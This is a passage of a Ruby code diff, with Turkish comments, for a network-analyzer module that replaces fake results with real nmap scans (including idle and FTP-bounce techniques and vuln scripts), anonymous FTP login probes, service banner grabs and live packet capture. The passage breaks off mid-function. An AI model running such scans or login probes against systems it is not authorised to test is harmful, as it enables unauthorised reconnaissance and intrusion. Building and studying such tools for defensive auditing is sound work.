+          emit_stage.call('launch', 5, "Gerçek nmap başlatılıyor: #{flags}")
+          timeout = [[options[:timeout].to_i, 30].max, 600].min
+          tool = NetworkAnalyzer::ToolIntegration.nmap(
+            target, flags: flags, timeout: timeout,
+            cancelled: -> { scan_cancelled?(scan_id) }
+          )
+
+          if tool[:cancelled] || tool[:status] == 'cancelled'
+            finalize_nmap_cancel(scan_id, results, target)
+            next
+          end
+          unless tool[:available]
+            finalize_nmap_error(scan_id, results, target, tool[:reason] || tool[:error] || 'nmap_scan_failed', tool)
+            next
+          end
+
+          emit_stage.call('parse', 92, 'Nmap XML çıktısı ayrıştırılıyor')
+          results[:command] = tool[:command]
+          results[:raw_excerpt] = tool[:raw_excerpt]
+          results[:summary] = tool[:summary]
+          results[:verification] = tool[:verification]
+          results[:stderr_excerpt] = tool[:stderr_excerpt]
+
+          hosts = Array(tool[:hosts])
+          results[:nmap_hosts] = hosts
+          results[:hosts] = hosts.map { |h| nmap_primary_address(h) }.reject(&:empty?).uniq
+          primary = hosts.first || {}
+          mac = Array(primary[:addresses]).find { |a| a[:type].to_s == 'mac' } || {}
+          results[:host_discovery] = {
+            target: target,
+            alive: hosts.any? { |h| h[:status].to_s == 'up' } || !hosts.empty?,
+            hostname: Array(primary[:hostnames]).first&.[](:name).to_s,
+            mac: mac[:address].to_s, vendor: mac[:vendor].to_s,
+            os: Array(primary[:os_matches]).first,
+            source: 'nmap_xml'
+          }
+
+          results[:open_ports] = hosts.flat_map do |h|
+            addr = nmap_primary_address(h)
+            Array(h[:ports]).map do |p|
+              version_parts = [p[:product], p[:version], p[:extrainfo]].map { |x| x.to_s.strip }.reject(&:empty?)
+              {
+                port: p[:port].to_i, protocol: p[:protocol].to_s,
+                state: p[:state].to_s, reason: p[:reason].to_s,
+                service: p[:service].to_s, banner: version_parts.join(' '),
+                version: p[:version].to_s, method: p[:method].to_s,
+                conf: p[:conf].to_s, cpe: Array(p[:cpe]),
+                scripts: Array(p[:scripts]), host: addr
+              }
+            end
+          end
+          results[:services] = results[:open_ports].select { |p| p[:state] == 'open' }.map do |p|
+            { port: p[:port], service: p[:service], state: p[:state],
+              banner: p[:banner], version: p[:version], protocol: p[:protocol] }
+          end
+
+          results[:os_matches] = Array(primary[:os_matches])
+          os = results[:os_matches].first
+          results[:os_guess] = if os && !os[:name].to_s.empty?
+                                 { name: os[:name], accuracy: os[:accuracy], method: 'nmap -O' }
+                               end
+
+          results[:scripts] = {}
+          hosts.each do |h|
+            Array(h[:ports]).each do |p|
+              scripts = Array(p[:scripts])
+              results[:scripts][p[:port]] = scripts unless scripts.empty?
+            end
+          end
+          host_scripts = Array(primary[:host_scripts])
+          results[:scripts]['host'] = host_scripts unless host_scripts.empty?
+
+          results[:traceroute] = Array(primary[:trace]).map do |hop|
+            { hop: hop[:ttl], ip: hop[:ip], host: hop[:host], rtt: hop[:rtt] }
+          end
+
+          nse_findings = []
+          results[:scripts].each do |port, scripts|
+            Array(scripts).each do |script|
+              id = script[:id].to_s
+              next unless id =~ /vuln|cve/i
+              output = script[:output].to_s
+              nse_findings << {
+                port: port.to_s == 'host' ? nil : port.to_i,
+                title: "NSE #{id}",
+                severity: 'info',
+                description: 'Nmap NSE çıktısı; önem derecesi otomatik çıkarılmadı.',
+                evidence: output[0, 1000],
+                cve: output[/CVE-\d{4}-\d{4,}/],
+                remediation: ''
+              }
+            end
+          end
+          results[:vulnerabilities] = nse_findings
+          results[:security_audit] = nse_findings.map do |v|
+            "#{v[:port] || 'host'} #{v[:title]} #{v[:cve] || ''}".strip
+          end
+          results[:audit_summary] = {
+            total: nse_findings.length, score: nil,
+            source: 'nmap --script=vuln', note: 'NSE kanıtları gösterilir; skor üretilmez.'
+          }
+
+          broadcast('nmap_audit', {
+            scan_id: scan_id, vulnerabilities: results[:vulnerabilities],
+            summary: results[:audit_summary]
+          })
+          results[:open_ports].select { |p| p[:state] == 'open' }.each do |p|
+            broadcast('nmap_port_found', { scan_id: scan_id, port: p[:port], service: p[:service] })
+          end
+
+          results[:status] = 'completed'
+          results[:end_time] = Time.now.to_s
+          results[:duration] = Time.now - Time.parse(results[:start_time])
+          STATE_MUTEX.synchronize do
+            STATE[:nmap_results][scan_id] = results
+            STATE[:active_scans].delete(scan_id)
+          end
+          add_network_event('nmap_complete', "Nmap tamamlandı: #{target} — #{results[:open_ports].count { |p| p[:state] == 'open' }} açık port", { scan_id: scan_id })
+          broadcast('nmap_complete', { scan_id: scan_id, results: results })
+        rescue => e
+          finalize_nmap_error(scan_id, results, target, e.message, { error: e.message })
+        end
+      end
+
+      scan_id
+    end
+
+    # Nmap Reference Guide (nmap.org/book/man-port-scanning-techniques.html,
+    # man-host-discovery.html) içindeki gerçek tarama teknikleri.
+    NMAP_TECHNIQUE_FLAGS = {
+      'syn' => '-sS', 'connect' => '-sT', 'udp' => '-sU', 'sctp_init' => '-sY',
+      'null' => '-sN', 'fin' => '-sF', 'xmas' => '-sX', 'ack' => '-sA',
+      'window' => '-sW', 'maimon' => '-sM', 'sctp_cookie' => '-sZ',
+      'protocol' => '-sO', 'ping' => '-sn', 'list' => '-sL'
+    }.freeze
+
+    def self.nmap_bool(value)
+      value == true || %w[true 1 yes].include?(value.to_s.downcase)
+    end
+
+    def self.nmap_safe_value(value, name)
+      text = value.to_s.strip
+      raise ArgumentError, "#{name}_invalid" if text.empty? || text !~ /\A[A-Za-z0-9._:@,\-]+\z/
+      text
+    end
+
+    def self.nmap_port_spec(value, name, default)
+      text = value.to_s.strip
+      text = default.to_s if text.empty?
+      return '' if text.empty?
+      raise ArgumentError, "#{name}_invalid" unless text =~ /\A[0-9,-]+\z/
+      text
+    end
+
+    def self.build_nmap_flags(options)
+      technique_key = options[:scan_type].to_s.strip.downcase
+      special = %w[idle ftp_bounce custom]
+      technique_key = 'syn' unless NMAP_TECHNIQUE_FLAGS.key?(technique_key) || special.include?(technique_key)
+
+      flags = []
+      case technique_key
+      when 'idle'
+        flags << "-sI #{nmap_safe_value(options[:zombie], 'zombie')}"
+      when 'ftp_bounce'
+        flags << "-b #{nmap_safe_value(options[:relay], 'ftp_relay')}"
+      when 'custom'
+        raw = options[:scanflags].to_s.strip.upcase
+        tokens = raw.scan(/URG|ACK|PSH|RST|SYN|FIN/).join
+        raise ArgumentError, 'scanflags_invalid' if raw.empty? || tokens != raw
+        flags << "--scanflags #{raw}"
+      else
+        flags << NMAP_TECHNIQUE_FLAGS[technique_key]
+      end
+
+      # Nmap izin verir: UDP veya bir SCTP tekniği, bir TCP tekniğiyle birleştirilebilir.
+      flags << '-sU' if nmap_bool(options[:combine_udp]) && !flags.include?('-sU')
+      flags << '-sY' if nmap_bool(options[:combine_sctp]) && !flags.include?('-sY')
+
+      port_scan = !%w[list ping].include?(technique_key) && !nmap_bool(options[:ping_only])
+      flags << '-sV' if port_scan && options[:service_scan] != false
+      flags << '-O' if port_scan && options[:os_detect] != false
+      flags << '-sC' if options[:script_scan] != false && technique_key != 'list'
+      flags << '--script=vuln' if port_scan && options[:security_audit] != false
+      # Nmap --traceroute'yu connect (-sT) ve idle (-sI) ile desteklemez.
+      traceroute_ok = !%w[connect idle list].include?(technique_key)
+      flags << '--traceroute' if nmap_bool(options[:traceroute]) && traceroute_ok
+
+      if options[:host_discovery] == false
+        flags << '-Pn'
+      else
+        tcp_ports = nmap_port_spec(options[:discovery_ports], 'discovery_ports', '80,443')
+        udp_ports = nmap_port_spec(options[:discovery_udp_ports], 'discovery_udp_ports', '40125')
+        sctp_ports = nmap_port_spec(options[:discovery_sctp_ports], 'discovery_sctp_ports', '80')
+        protocols = nmap_port_spec(options[:discovery_protocols], 'discovery_protocols', '1,2,4')
+        probes = {
+          'syn' => "-PS#{tcp_ports}", 'ack' => "-PA#{tcp_ports}",
+          'udp' => "-PU#{udp_ports}", 'sctp' => "-PY#{sctp_ports}",
+          'icmp_echo' => '-PE', 'icmp_timestamp' => '-PP', 'icmp_mask' => '-PM',
+          'protocol' => "-PO#{protocols}"
+        }
+        Array(options[:discovery_probes]).map(&:to_s).uniq.each do |probe|
+          flags << probes[probe] if probes.key?(probe)
+        end
+        flags << '-sn' if nmap_bool(options[:ping_only])
+        flags << '--disable-arp-ping' if nmap_bool(options[:disable_arp_ping])
+      end
+
+      flags << '--reason' if options[:reason] != false
+      flags << '--open' if options[:show_closed] != true && port_scan
+
+      if port_scan
+        port_text = nmap_port_spec(options[:ports], 'ports', '')
+        if port_text.empty?
+          flags << '--top-ports 100'
+        elsif port_text == '1-65535'
+          flags << '-p-'
+        else
+          flags << "-p #{port_text}"
+        end
+      end
+
+      timing = options[:timing].to_s
+      timing = '4' unless timing =~ /\A[0-5]\z/
+      flags << "-T#{timing}"
+      flags << "--max-rate #{options[:max_rate].to_i}" if options[:max_rate].to_s =~ /\A\d+\z/ && options[:max_rate].to_i.positive?
+      flags << "--max-retries #{options[:max_retries].to_i}" if options[:max_retries].to_s =~ /\A\d+\z/
+      flags.join(' ')
+    end
+
+    def self.nmap_primary_address(host)
+      Array(host[:addresses]).find { |a| a[:type].to_s == 'ipv4' }&.[](:address).to_s
+    end
+
+    def self.finalize_nmap_error(scan_id, results, target, error, detail)
+      results[:status] = 'error'
+      results[:error] = error.to_s[0, 200]
+      results[:detail] = detail
+      results[:end_time] = Time.now.to_s
+      results[:duration] = begin
+        Time.now - Time.parse(results[:start_time])
+      rescue
+        nil
+      end
+      STATE_MUTEX.synchronize do
+        STATE[:nmap_results][scan_id] = results
+        STATE[:active_scans].delete(scan_id)
+      end
+      add_network_event('nmap_error', "Nmap başarısız: #{target} — #{results[:error]}", { scan_id: scan_id })
+      broadcast('nmap_error', { scan_id: scan_id, error: results[:error], detail: detail })
+    end
+
+    def self.scan_cancelled?(scan_id)
+      STATE_MUTEX.synchronize do
+        st = STATE[:active_scans][scan_id]
+        !!(st && (st[:cancel] || st[:status] == 'cancelled'))
+      end
+    end
+
+    def self.cancel_nmap_scan(scan_id)
+      STATE_MUTEX.synchronize do
+        scan = STATE[:active_scans][scan_id]
+        if scan
+          scan[:cancel] = true
+          scan[:status] = 'cancelled'
+        end
+        if STATE[:nmap_results][scan_id]
+          STATE[:nmap_results][scan_id][:status] = 'cancelled'
+        end
+      end
+      true
     end
 
     def self.parse_port_range(port_str)
@@ -532,20 +1271,25 @@ module NetworkAnalyzer
       end
     end
 
+    # TTL yalnızca ipucudur; örnek güven yüzdesi verilmez.
     def self.detect_os(target)
+      ttl = nil
       begin
         cmd    = NetworkAnalyzer::Portable.ttl_ping_cmd(target)
         output = `#{cmd}`
         ttl    = output[/ttl[=:](\d+)/i, 1].to_i
-        case ttl
-        when 64       then { name: 'Linux/Unix',       confidence: '85%' }
-        when 128      then { name: 'Windows',           confidence: '90%' }
-        when 255      then { name: 'Cisco/Network',     confidence: '80%' }
-        else               { name: 'Unknown',           confidence: '0%'  }
-        end
       rescue
-        { name: 'Unknown', confidence: '0%' }
       end
+      name = case ttl
+             when 64  then 'Linux/Unix (TTL ipucu)'
+             when 128 then 'Windows (TTL ipucu)'
+             when 255 then 'Cisco/Network (TTL ipucu)'
+             else 'Unknown'
+             end
+      {
+        name: name, method: 'ttl_hint', ttl: ttl, confidence: nil,
+        note: 'TTL tahminidir; kesin OS tespiti için nmap -O veya p0f gereklidir.'
+      }
     end
 
     def self.run_nmap_scripts(target, open_ports)
@@ -569,76 +1313,455 @@ module NetworkAnalyzer
       scripts
     end
 
+    # Aşağıdaki kontroller gerçek protokol denemeleridir. Sabit sonuç döndürülmez.
     def self.check_ftp_vulns(target)
-      [{ name: 'ftp-anon', output: 'Anonymous FTP login allowed', risk: 'medium' }]
+      sock = nil
+      begin
+        sock = Socket.tcp(target, 21, connect_timeout: 2)
+        banner  = Timeout.timeout(2) { sock.gets }.to_s.strip
+        sock.write("USER anonymous\r\n")
+        user_resp = Timeout.timeout(2) { sock.gets }.to_s.strip
+        sock.write("PASS anonymous@example.com\r\n")
+        pass_resp = Timeout.timeout(2) { sock.gets }.to_s.strip
+        sock.write("QUIT\r\n") rescue nil
+        allowed = user_resp.start_with?('331') && pass_resp.start_with?('230')
+        [{
+          name: 'ftp-anon',
+          output: allowed ? 'Anonymous girişe izin verildi (331 → 230)' : "Anonymous giriş reddedildi (#{user_resp[0, 3]})",
+          risk: allowed ? 'high' : 'info',
+          evidence: { banner: safe_text(banner, 200), user: safe_text(user_resp, 200), pass: safe_text(pass_resp, 200) }
+        }]
+      rescue => e
+        [{ name: 'ftp-anon', output: "FTP denemesi başarısız: #{safe_text(e.message, 120)}", risk: 'info' }]
+      ensure
+        sock&.close rescue nil
+      end
     end
 
     def self.check_ssh_vulns(target, banner)
-      vulns = []
-      if banner && banner.include?('OpenSSH_4')
-        vulns << { name: 'ssh-old-version', output: 'Old SSH version detected', risk: 'high' }
+      text = safe_text(banner.to_s, 200)
+      match = text.match(/OpenSSH[_-](\d+)\.(\d+)/)
+      if match && (match[1].to_i < 7 || (match[1].to_i == 7 && match[2].to_i < 4))
+        [{
+          name: 'ssh-old-version', output: "Eski OpenSSH sürümü: #{text}", risk: 'high',
+          evidence: { banner: text, basis: 'banner sürümü' }
+        }]
+      else
+        [{
+          name: 'ssh-banner', output: text.empty? ? 'SSH banner alınamadı' : "SSH banner: #{text}", risk: 'info',
+          evidence: { banner: text }
+        }]
       end
-      vulns
     end
 
     def self.check_http_vulns(target, port)
-      [{ name: 'http-title', output: 'Web server detected', risk: 'info' }]
+      scheme = [443, 8443].include?(port.to_i) ? 'https' : 'http'
+      begin
+        uri  = URI("#{scheme}://#{target}:#{port}/")
+        http = Net::HTTP.new(uri.host, uri.port)
+        http.use_ssl = (scheme == 'https')
+        http.verify_mode = OpenSSL::SSL::VERIFY_NONE if http.use_ssl?
+        http.open_timeout = 2
+        http.read_timeout = 3
+        res   = http.request(Net::HTTP::Get.new(uri.request_uri))
+        title = res.body.to_s[/<title[^>]*>(.*?)<\/title>/i, 1].to_s.strip
+        [{
+          name: 'http-title', output: "HTTP #{res.code} · #{title[0, 120]}", risk: 'info',
+          evidence: { status: res.code.to_i, server: safe_text(res['server'].to_s, 120), title: safe_text(title, 120) }
+        }]
+      rescue => e
+        [{ name: 'http-title', output: "HTTP isteği başarısız: #{safe_text(e.message, 120)}", risk: 'info' }]
+      end
     end
 
     def self.check_smb_vulns(target)
-      [{ name: 'smb-security-mode', output: 'SMB signing not required', risk: 'medium' }]
+      sock = nil
+      begin
+        sock = Socket.tcp(target, 445, connect_timeout: 2)
+        sock.close
+        sock = nil
+        [{
+          name: 'smb-port', output: 'TCP/445 açık; SMB signing durumu doğrulanamadı', risk: 'info',
+          evidence: { verified: false, reason: 'SMB protokol istemcisi (enum4linux/smbclient) gerekli' }
+        }]
+      rescue => e
+        [{ name: 'smb-port', output: "Bağlantı başarısız: #{safe_text(e.message, 120)}", risk: 'info' }]
+      ensure
+        sock&.close rescue nil
+      end
     end
 
     def self.check_mysql_vulns(target)
-      [{ name: 'mysql-info', output: 'MySQL server detected', risk: 'info' }]
+      sock = nil
+      begin
+        sock = Socket.tcp(target, 3306, connect_timeout: 2)
+        greeting = Timeout.timeout(2) { sock.readpartial(512) }.to_s
+        sock.close
+        sock = nil
+        version = greeting[/(\d+\.\d+\.\d+)/, 1]
+        [{
+          name: 'mysql-info', output: version ? "MySQL greeting sürümü: #{version}" : 'MySQL greeting okunamadı', risk: 'info',
+          evidence: { banner: safe_text(greeting, 200), version: version }
+        }]
+      rescue => e
+        [{ name: 'mysql-info', output: "Bağlantı başarısız: #{safe_text(e.message, 120)}", risk: 'info' }]
+      ensure
+        sock&.close rescue nil
+      end
     end
 
     # ==========================================
     # PACKET CAPTURE
     # ==========================================
     
-    def self.start_packet_capture(interface = nil)
-      Thread.new do
+    # Gerçek paket yakalama: tshark (Npcap), tcpdump veya Windows pktmon.
+    # Sahte paket üretimi tamamen kaldırıldı; araç yoksa açık hata döner.
+    def self.find_tool(name, extra_paths = [])
+      return name if name.to_s.match?(/[\\\/]/) && File.file?(name.to_s)
+      candidates = []
+
+      if NetworkAnalyzer::Portable.windows?
         begin
-          # Sadece bir kez discover et, döngü içinde değil
-          iface = interface || begin
-            net = discover_current_network
-            net&.[](:interface) || 'eth0'
-          end
-          STATE_MUTEX.synchronize { STATE[:capturing] = true }
-
-          add_network_event('capture_started', "Packet capture started on #{iface}")
-
-          loop do
-            break unless STATE_MUTEX.synchronize { STATE[:capturing] }
-            sleep 0.1
-
-            fake_pkt = generate_fake_packet
-            process_packet(fake_pkt)
-          end
-        rescue => e
-          puts "Capture error: #{e.message}"
-          add_network_event('error', "Packet capture error: #{e.message}")
+          out, _err, status = Open3.capture3('where.exe', name.to_s)
+          candidates.concat(out.to_s.lines.map(&:strip)) if status.success?
+        rescue
         end
+        [ENV['ProgramFiles'], ENV['ProgramFiles(x86)'], ENV['LOCALAPPDATA'], ENV['SystemRoot']].compact.each do |base|
+          candidates << File.join(base, 'Wireshark', "#{name}.exe")
+          candidates << File.join(base, 'Npcap', "#{name}.exe")
+          candidates << File.join(base, 'System32', "#{name}.exe") if base == ENV['SystemRoot']
+        end
+      else
+        extra_paths.each { |p| candidates << p }
+        %w[/usr/bin /usr/local/bin /opt/homebrew/bin /sbin /usr/sbin].each do |dir|
+          candidates << File.join(dir, name.to_s)
+        end
+        begin
+          out, status = Open3.capture2('sh', '-c', "command -v #{name.to_s}")
+          candidates << out.to_s.strip if status.success?
+        rescue
+        end
+      end
+
+      extra_paths.each { |p| candidates << p }
+      candidates.map { |p| p.to_s.tr('\\', '/') }.uniq.find do |p|
+        File.file?(p) && (NetworkAnalyzer::Portable.windows? || File.executable?(p))
       end
     end
 
-    def self.generate_fake_packet
-      src = "192.168.1.#{rand(2..254)}"
-      dst_pool = ['8.8.8.8', '1.1.1.1', '192.168.1.1'] + (STATE[:discovered_ips] || []).sample(3)
-      
+    def self.capture_capabilities
+      tshark_paths = [
+        File.join(ENV['ProgramFiles'].to_s, 'Wireshark', 'tshark.exe'),
+        File.join(ENV['ProgramFiles(x86)'].to_s, 'Wireshark', 'tshark.exe'),
+        File.join(ENV['LOCALAPPDATA'].to_s, 'Programs', 'Wireshark', 'tshark.exe')
+      ].reject { |p| p.include?('/tshark.exe') && p.start_with?('/tshark.exe') }
+      tshark = find_tool('tshark', tshark_paths)
+      tcpdump = find_tool('tcpdump', ['/usr/sbin/tcpdump', '/usr/bin/tcpdump', '/opt/homebrew/sbin/tcpdump'])
+      pktmon = NetworkAnalyzer::Portable.windows? ? find_tool('pktmon') : nil
+      pktmon_ok = pktmon ? pktmon_usable?(pktmon) : false
+      available = []
+      available << 'tshark' if tshark
+      available << 'tcpdump' if tcpdump
+      available << 'pktmon' if pktmon_ok
+      message = if tshark
+                  'Wireshark/tshark bulundu — gerçek paket yakalama hazır (Npcap gerekir).'
+                elsif tcpdump
+                  'tcpdump bulundu — gerçek paket yakalama hazır (root/capability gerekebilir).'
+                elsif pktmon_ok
+                  'Windows pktmon hazır — gerçek paket yakalama başlatılabilir.'
+                else
+                  'Gerçek paket yakalama hazır değil: Wireshark/Npcap (tshark) veya tcpdump kurun; pktmon için yönetici yetkisi gerekir. Sahte paket üretilmez.'
+                end
+      { tshark: tshark, tcpdump: tcpdump, pktmon: pktmon, pktmon_usable: pktmon_ok,
+        available: available, message: message }
+    end
+
+    def self.pktmon_usable?(path)
+      return false unless path
+      _out, err, status = Open3.capture3(path.to_s, 'status')
+      status.success? && err.to_s !~ /access denied|erişim engellendi|failed to communicate/i
+    rescue
+      false
+    end
+
+    def self.select_capture_backend
+      caps = capture_capabilities
+      return { kind: 'tshark', path: caps[:tshark] } if caps[:tshark]
+      return { kind: 'tcpdump', path: caps[:tcpdump] } if caps[:tcpdump]
+      if caps[:pktmon] && pktmon_usable?(caps[:pktmon])
+        return { kind: 'pktmon', path: caps[:pktmon] }
+      end
+      nil
+    end
+
+    def self.tshark_devices(path)
+      out, status = Open3.capture2(path.to_s, '-D')
+      return [] unless status.success?
+      out.to_s.each_line.filter_map do |line|
+        if line =~ /^\s*(\d+)\.(\S+)\s*(.*)$/
+          { id: $1.to_i, name: $2, description: $3.to_s.strip }
+        end
+      end
+    rescue
+      []
+    end
+
+    def self.resolve_capture_device(interface, backend)
+      return nil if interface.to_s.strip.empty?
+      target = interface.to_s.strip
+      devices = backend[:kind] == 'tshark' ? tshark_devices(backend[:path]) : []
+      return target if devices.empty?
+
+      down = target.downcase
+      match = devices.find { |d| d[:name].to_s.downcase == down || d[:description].to_s.downcase == down }
+      sys = list_interfaces.find { |i| i[:name].to_s.downcase == down }
+      if match.nil? && sys
+        desc = sys[:description].to_s.downcase
+        match = devices.find { |d| !desc.empty? && d[:description].to_s.downcase.include?(desc) } unless desc.empty?
+        mac = sys[:mac].to_s.downcase.delete(':')
+        match ||= devices.find { |d| !mac.empty? && d[:name].to_s.downcase.include?(mac) } unless mac.empty?
+      end
+      match ||= devices.find { |d| d[:description].to_s.downcase.include?(down) || d[:name].to_s.downcase.include?(down) }
+      match ? match[:name] : target
+    end
+
+    def self.build_capture_command(backend, interface, filter)
+      device = resolve_capture_device(interface, backend)
+      case backend[:kind]
+      when 'tshark'
+        cmd = [backend[:path]]
+        cmd += ['-i', device] if device
+        cmd += ['-l', '-n', '-T', 'fields', '-E', "separator=\t", '-E', 'occurrence=f', '-E', 'quote=n']
+        %w[frame.time_epoch ip.src ip.dst ipv6.src ipv6.dst _ws.col.Protocol frame.len
+           tcp.srcport tcp.dstport udp.srcport udp.dstport icmp.type _ws.col.Info
+           eth.src eth.dst ip.ttl tcp.flags].each { |field| cmd += ['-e', field] }
+        cmd += ['-f', filter.to_s.strip] if filter.to_s.strip != ''
+        cmd
+      when 'tcpdump'
+        cmd = [backend[:path], '-l', '-n', '-tt', '-s', '0']
+        cmd += ['-i', device] if device
+        cmd << filter.to_s.strip if filter.to_s.strip != ''
+        cmd
+      when 'pktmon'
+        [backend[:path], 'start', '--capture', '--log-mode', 'real-time',
+         '--pkt-size', '0', '--comp', 'nics', '--type', 'all']
+      else
+        nil
+      end
+    end
+
+    def self.parse_tshark_line(line)
+      f = line.to_s.strip.split("\t", -1)
+      return nil if f.length < 6
+      src = f[1].to_s.empty? ? f[3].to_s : f[1].to_s
+      dst = f[2].to_s.empty? ? f[4].to_s : f[2].to_s
+      return nil if src.empty? || dst.empty?
+
+      flags = {}
+      flag_map = { 's' => :syn, 'a' => :ack, 'f' => :fin, 'p' => :psh, 'r' => :rst, 'u' => :urg }
+      f[16].to_s.downcase.scan(/[safpru]/).uniq.each { |c| flags[flag_map[c]] = true }
+
       {
-        timestamp: Time.now.to_f,
-        src_ip: src,
-        dst_ip: dst_pool.sample,
-        protocol: ["TCP", "UDP", "ICMP", "HTTP", "DNS"].sample,
-        length: rand(40..1500),
-        src_port: rand(1024..65535),
-        dst_port: [80, 443, 53, 22, 3389, 8080, 443, 443].sample,
-        ttl: rand(64..128),
-        flags: { syn: [true, false].sample, ack: [true, false].sample, psh: [true, false].sample },
-        payload_size: rand(0..1400)
+        timestamp: (f[0].to_f rescue Time.now.to_f),
+        src_ip: safe_text(src, 64), dst_ip: safe_text(dst, 64),
+        protocol: safe_text(f[5].to_s, 16).upcase,
+        length: f[6].to_i,
+        src_port: f[7].to_s.empty? ? f[9].to_i : f[7].to_i,
+        dst_port: f[8].to_s.empty? ? f[10].to_i : f[8].to_i,
+        ttl: f[15].to_i,
+        flags: flags,
+        info: safe_text(f[12].to_s, 300),
+        src_mac: safe_text(f[13].to_s, 32), dst_mac: safe_text(f[14].to_s, 32),
+        capture: 'tshark'
       }
+    rescue
+      nil
+    end
+
+    def self.parse_tcpdump_line(line)
+      text = line.to_s
+      ip4 = '(?:\d{1,3}(?:\.\d{1,3}){3})'
+      m = text.match(/^\s*(\d+\.\d+)\s+IP\s+(#{ip4})\.(\d+)\s+>\s+(#{ip4})\.(\d+)/o)
+      if m
+        ts = m[1].to_f
+        src = m[2]
+        src_port = m[3].to_i
+        dst = m[4]
+        dst_port = m[5].to_i
+      else
+        m = text.match(/^\s*(\d+\.\d+)\s+IP6?\s+(\S+)\s+>\s+(\S+)/)
+        return nil unless m
+        ts = m[1].to_f
+        src = m[2].to_s.sub(/:\d+$/, '')
+        dst = m[3].to_s.sub(/:\d+$/, '')
+        src_port = nil
+        dst_port = nil
+      end
+      proto = if text =~ /ICMP/i then 'ICMP'
+              elsif text =~ /\bUDP\b/i then 'UDP'
+              elsif text =~ /Flags\s*\[/i then 'TCP'
+              else 'IP'
+              end
+      {
+        timestamp: ts,
+        src_ip: safe_text(src.to_s, 64), dst_ip: safe_text(dst.to_s, 64),
+        protocol: proto,
+        length: text[/len\s+(\d+)/i, 1].to_i,
+        src_port: src_port.to_i, dst_port: dst_port.to_i,
+        info: safe_text(text, 300), capture: 'tcpdump'
+      }
+    rescue
+      nil
+    end
+
+    def self.parse_pktmon_line(line)
+      text = line.to_s
+      ips = text.scan(/\b(?:\d{1,3}\.){3}\d{1,3}\b/)
+      return nil if ips.length < 2
+      ts_raw = text[/(\d{4}-\d{2}-\d{2}[ T]\d{2}:\d{2}:\d{2}(?:[.,]\d+)?)/, 1]
+      ts = ts_raw ? (Time.parse(ts_raw.tr(',', '.')) rescue Time.now).to_f : Time.now.to_f
+      proto = if text =~ /ICMP/i then 'ICMP'
+              elsif text =~ /UDP/i then 'UDP'
+              elsif text =~ /TCP/i then 'TCP'
+              elsif text =~ /ARP/i then 'ARP'
+              else 'IP'
+              end
+      {
+        timestamp: ts,
+        src_ip: ips[0], dst_ip: ips[1],
+        protocol: proto,
+        length: text[/len[:=\s]+(\d+)/i, 1].to_i,
+        src_port: (text[/(?:\.|:)(\d{1,5})\s*(?:>|->)\s*(?:\.|:)(\d{1,5})/, 1] || 0).to_i,
+        dst_port: (text[/(?:\.|:)(\d{1,5})\s*(?:>|->)\s*(?:\.|:)(\d{1,5})/, 2] || 0).to_i,
+        info: safe_text(text, 300), capture: 'pktmon'
+      }
+    rescue
+      nil
+    end
+
+    def self.parse_capture_line(line, backend)
+      case backend[:kind]
+      when 'tshark'  then parse_tshark_line(line)
+      when 'tcpdump' then parse_tcpdump_line(line)
+      when 'pktmon'  then parse_pktmon_line(line)
+      end
+    end
+
+    def self.packet_matches_filter?(pkt, filter)
+      return true if filter.to_s.strip.empty?
+      f = filter.to_s.downcase
+      if (m = f.match(/port\s+(\d+)/))
+        return true if pkt[:src_port].to_i == m[1].to_i || pkt[:dst_port].to_i == m[1].to_i
+      end
+      if (m = f.match(/host\s+(\S+)/))
+        return true if [pkt[:src_ip], pkt[:dst_ip]].compact.any? { |v| v.to_s.downcase.include?(m[1]) }
+      end
+      if %w[tcp udp icmp arp].include?(f.strip)
+        return true if pkt[:protocol].to_s.downcase == f.strip
+      end
+      [pkt[:protocol], pkt[:src_ip], pkt[:dst_ip], pkt[:info], pkt[:src_mac], pkt[:dst_mac]]
+        .compact.any? { |v| v.to_s.downcase.include?(f) }
+    end
+
+    def self.capture_error(message)
+      safe = safe_text(message, 300)
+      STATE_MUTEX.synchronize do
+        STATE[:capturing] = false
+        STATE[:capture_error] = safe
+        STATE[:capture_pid] = nil
+      end
+      add_network_event('error', "Packet capture error: #{safe}")
+      broadcast('capture_error', { error: safe })
+      { status: 'error', error: safe }
+    end
+
+    def self.start_packet_capture(interface = nil, filter = nil)
+      stop_packet_capture if STATE_MUTEX.synchronize { STATE[:capturing] || !STATE[:capture_pid].nil? }
+
+      backend = select_capture_backend
+      return capture_error(capture_capabilities[:message]) unless backend
+
+      device = resolve_capture_device(interface, backend)
+      cmd = build_capture_command(backend, interface, filter)
+      return capture_error('Paket yakalama komutu oluşturulamadı') unless cmd
+
+      started = Time.now.to_f
+      STATE_MUTEX.synchronize do
+        STATE[:capturing] = true
+        STATE[:capture_error] = nil
+        STATE[:capture_backend] = backend[:kind]
+        STATE[:capture_interface] = device || 'default'
+        STATE[:capture_filter] = filter.to_s
+        STATE[:capture_started] = started
+      end
+
+      begin
+        stdin, output, wait_thr = Open3.popen2e(*cmd)
+        stdin.close
+        pid = wait_thr.pid
+        STATE_MUTEX.synchronize { STATE[:capture_pid] = pid }
+
+        thread = Thread.new do
+          begin
+            output.each_line do |line|
+              break unless STATE_MUTEX.synchronize { STATE[:capturing] }
+              pkt = parse_capture_line(line, backend)
+              next unless pkt
+              next unless packet_matches_filter?(pkt, filter)
+              process_packet(pkt)
+            end
+            status = wait_thr.value
+            intentional = STATE_MUTEX.synchronize { !STATE[:capturing] }
+            unless intentional
+              msg = "Capture process exited (#{status.exitstatus || status.signo || 'unknown'}). " \
+                    "#{backend[:kind]} gerçek yakalama için gerekli yetki/arayüzü kontrol edin."
+              capture_error(msg)
+            end
+          rescue => e
+            capture_error(e.message)
+          ensure
+            output.close rescue nil
+          end
+        end
+        STATE_MUTEX.synchronize { STATE[:capture_thread] = thread }
+
+        label = "#{backend[:kind]} (#{device || 'default'})"
+        add_network_event('capture_started', "Real packet capture started on #{label}")
+        broadcast('capture_started', {
+          backend: backend[:kind], interface: device || 'default', filter: filter.to_s
+        })
+        { status: 'started', backend: backend[:kind], interface: device || 'default', filter: filter.to_s }
+      rescue => e
+        capture_error(e.message)
+      end
+    end
+
+    def self.stop_packet_capture
+      pid, thread, backend = STATE_MUTEX.synchronize do
+        values = [STATE[:capture_pid], STATE[:capture_thread], STATE[:capture_backend]]
+        STATE[:capturing] = false
+        STATE[:capture_pid] = nil
+        STATE[:capture_thread] = nil
+        values
+      end
+
+      if pid
+        begin
+          Process.kill('TERM', pid)
+          sleep 0.2
+          Process.kill('KILL', pid)
+        rescue
+        end
+      end
+      if backend == 'pktmon' && NetworkAnalyzer::Portable.windows?
+        path = capture_capabilities[:pktmon]
